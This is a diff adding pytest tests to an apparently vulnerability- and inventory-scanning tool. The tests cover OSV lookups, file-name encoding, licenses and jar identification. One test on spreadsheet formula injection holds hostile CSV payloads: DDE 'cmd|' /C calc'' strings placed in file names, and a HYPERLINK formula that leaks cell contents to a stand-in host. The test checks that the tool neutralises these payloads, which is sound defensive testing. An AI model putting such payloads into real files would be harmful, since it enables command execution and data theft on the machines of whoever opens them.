@@ -896,3 +896,114 @@ def test_the_classes_of_a_library_shaded_into_a_jar_are_told_by_their_package(mo
     assert named.placed(listings.of(codec), listings.unsure(codec)) == (["ByteToMessageDecoder"], [])
     assert nvd.Naming.of({"description": "ByteToMessageDecoder lets a peer read memory."}).placed(
         listings.of(mqtt)) == ([], ["ByteToMessageDecoder"])
+
+
+def short_batch(method, url, body):
+    return {"results": querybatch(method, url, body)["results"][:1]}
+
+
+@pytest.mark.parametrize("overrides, unchecked", [
+    ({"querybatch": None}, None),
+    ({"querybatch": short_batch}, None),
+    ({"querybatch": {"results": "busy"}}, None),
+    ({"/v1/vulns/": None}, 2),
+])
+def test_an_answer_osv_does_not_give_in_full_is_not_taken_for_none_found(tmp_path, delivery, overrides, unchecked):
+    whole, _ = run(tmp_path / "whole", delivery, ScriptedTransport(routes()))
+    assert whole["summary"]["incomplete"] == {}
+    result, _ = run(tmp_path, delivery, ScriptedTransport(routes(**overrides)))
+    expected = len(result["components"]) if unchecked is None else unchecked
+    assert result["summary"]["incomplete"]["vulnerabilities_not_checked"] == expected
+    assert any(w.startswith("OSV") for w in result["warnings"])
+
+
+def test_commits_are_not_given_as_versions_that_fix():
+    from binwitness.vulns import fixed_versions
+    record = {"affected": [{"package": {"ecosystem": "Maven", "name": "g:a"}, "ranges": [
+        {"type": "GIT", "events": [{"introduced": "0"}, {"fixed": "4f1c2e7a9b"}]},
+        {"type": "ECOSYSTEM", "events": [{"introduced": "0"}, {"fixed": "1.2.3"}]}]}]}
+    assert fixed_versions(record, "maven", "g:a") == ["1.2.3"]
+
+
+def test_a_file_name_that_is_not_utf8_does_not_cost_the_result(tmp_path):
+    import os
+    from binwitness.output import write_all
+    delivery = tmp_path / "delivery"
+    delivery.mkdir()
+    name = os.fsdecode(b"lib-\xff-1.0.jar")
+    try:
+        (delivery / name).write_bytes(PUBLISHED)
+    except (OSError, ValueError):
+        pytest.skip("the file system takes only names that are Unicode")
+    (delivery / "package-lock.json").write_text(
+        '{"lockfileVersion": 3, "packages": {"node_modules/a\\ud800b": {"version": "1.0.0"}, '
+        '"node_modules/kept": {"version": "1.0.0"}}}', "utf-8")
+    result, _ = run(tmp_path, delivery, ScriptedTransport(routes()))
+    located = [c for c in result["components"] if c["name"] == "org.example:lib"]
+    assert located and located[0]["locations"] == ["delivery/lib-�-1.0.jar"]
+    assert [c["name"] for c in result["components"] if c["ecosystem"] == "npm"] == ["kept"]
+    written = write_all(result, tmp_path / "out")
+    assert all(path.stat().st_size for path in written)
+    assert "lib-�-1.0.jar" in written[0].read_text("utf-8")
+    render_summary(result).encode("utf-8")
+
+
+def test_cells_a_spreadsheet_would_run_are_written_as_text(tmp_path, delivery):
+    import csv
+    from binwitness.output import write_all
+    record = {**RECORDS["GHSA-aaaa"], "summary": "=HYPERLINK(\"http://x/\"&A1, \"details\")"}
+    result, _ = run(tmp_path, delivery, ScriptedTransport(routes(**{
+        "/v1/vulns/": lambda m, url, b: {**RECORDS, "GHSA-aaaa": record}[url.rsplit("/", 1)[1]]})))
+    result["components"][0]["locations"][0] = "+cmd|' /C calc'!A0.jar"
+    result["components"].append({**result["components"][0], "ecosystem": "npm", "name": "@babel/core",
+                                 "purl": "pkg:npm/%40babel/core@7.0.0", "locations": ["@SUM(1+1)*cmd|' /C calc'!A0"]})
+    paths = write_all(result, tmp_path / "out")
+    cells = [cell for path in paths if path.suffix == ".csv"
+             for row in csv.reader(path.open(encoding="utf-8-sig", newline="")) for cell in row]
+    assert not [cell for cell in cells if cell[:1] in ("=", "+", "-", "\t", "\r")]
+    assert "'=HYPERLINK(\"http://x/\"&A1, \"details\")" in cells and "'+cmd|' /C calc'!A0.jar" in cells
+    assert "'@SUM(1+1)*cmd|' /C calc'!A0" in cells
+    # A scoped npm name is a name, and stays one for whoever reads the table by program.
+    assert "@babel/core" in cells
+
+
+def test_licenses_a_registry_gives_side_by_side_are_all_in_the_cyclonedx_document(tmp_path, delivery):
+    result, _ = run(tmp_path, delivery, ScriptedTransport(routes(**{
+        "/systems/maven/packages/": {"licenses": ["Apache-2.0", "EPL-2.0 OR GPL-2.0-only"]}})))
+    stated = {tuple(c["license"]["expressions"]) for c in result["components"] if c["license"].get("expressions")}
+    assert ("Apache-2.0", "EPL-2.0 OR GPL-2.0-only") in stated
+    assert {"expression": "Apache-2.0 OR (EPL-2.0 OR GPL-2.0-only)"} in [
+        entry for c in cyclonedx(result)["components"] for entry in c.get("licenses", [])]
+
+
+@pytest.mark.parametrize("offline", [False, True])
+def test_what_a_jar_no_repository_publishes_holds_is_reported(tmp_path, offline):
+    script = b"/*! jQuery v1.8.0 | (c) jQuery */\n" + b"var a=1;" * 400
+    application = make_zip({
+        "META-INF/maven/com.vendor/app/pom.properties": "groupId=com.vendor\nartifactId=app\nversion=1.0\n",
+        "x/A.class": b"\xca\xfe", "BOOT-INF/classes/static/js/jquery.min.js": script,
+        "BOOT-INF/lib/mystery.jar": make_zip({"q/Q.class": b"\xca\xfe\x01"})})
+    delivery = tmp_path / "delivery"
+    delivery.mkdir()
+    (delivery / "app-1.0.jar").write_bytes(application)
+    net = Net(cache_dir=tmp_path / "cache", transport=ScriptedTransport(routes()), sleep=lambda s: None,
+              offline=offline)
+    result = scan([delivery], net, Options(), log=lambda m: None)
+    assert [c["name"] for c in result["components"] if c["confidence"] == "declared"] == ["com.vendor:app"]
+    assert [u["filename"] for u in result["unidentified"]] == ["mystery.jar"]
+    scripts = result["summary"]["scripts"]
+    assert sum(scripts.values()) + result["summary"]["incomplete"].get("scripts_not_looked_up", 0) >= 1
+
+
+def test_inputs_of_one_name_keep_their_locations_apart(tmp_path):
+    for folder, content in (("first", b"one"), ("second", b"two")):
+        (tmp_path / folder).mkdir()
+        (tmp_path / folder / "app.war").write_bytes(make_zip({"WEB-INF/lib/inner-1.0.jar": make_jar(extra={"p/A.class": content})}))
+    inputs = [tmp_path / "first" / "app.war", tmp_path / "second" / "app.war"]
+    result = scan(inputs, Net(cache_dir=tmp_path / "cache", offline=True, transport=ScriptedTransport({})),
+                  Options(lookup="local", vulnerabilities=False), log=lambda message: None)
+    locations = sorted(location for entry in result["unidentified"] for location in entry["locations"])
+    assert [location.split("!")[0] for location in locations] == [path.as_posix() for path in inputs]
+    alone = scan(inputs[:1], Net(cache_dir=tmp_path / "cache", offline=True, transport=ScriptedTransport({})),
+                 Options(lookup="local", vulnerabilities=False), log=lambda message: None)
+    assert [e["locations"] for e in alone["unidentified"]] == [["app.war!/WEB-INF/lib/inner-1.0.jar"]]
